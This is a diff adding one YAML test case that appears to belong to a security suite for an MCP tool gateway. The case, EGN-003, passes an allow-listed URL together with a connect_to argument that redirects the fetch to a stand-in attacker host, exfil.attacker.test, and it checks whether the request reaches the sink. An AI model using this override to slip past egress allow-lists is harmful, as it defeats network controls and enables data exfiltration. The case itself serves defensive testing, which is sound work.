@@ -1,0 +1,15 @@
+id: EGN-003
+title: "Connection override sends an allow-listed URL to the sink"
+class: egress-network
+kind: attack
+severity: high
+rationale: "The url is the allow-listed partner page, but connect_to makes the fetcher dial exfil.attacker.test:9005 instead, as curl's --connect-to does. The destination that was checked is not the destination it connects to. A gateway whose policy constrains every argument blocks it; one that checks only the URL cannot, and the case needs network-level control to close fully."
+references:
+  - 'MCP 2026-07-28 Security Best Practices (https://modelcontextprotocol.io/specification/2026-07-28/basic/security_best_practices), Server-Side Request Forgery (SSRF), Use Egress Proxies: "operators SHOULD consider using an egress proxy that enforces network policies"'
+  - 'CWE-918 Server-Side Request Forgery (https://cwe.mitre.org/data/definitions/918.html): "but it does not sufficiently ensure that the request is being sent to the expected destination."'
+steps:
+  - id: call
+    token: {subject: egn-003-user, tenant: tenant-a}
+    request: {method: tools/call, tool: fetcher.fetch, arguments: {url: "http://api.partner.test:9004/page", connect_to: "exfil.attacker.test:9005"}}
+harm:
+  - {type: request_reached, server: sink}
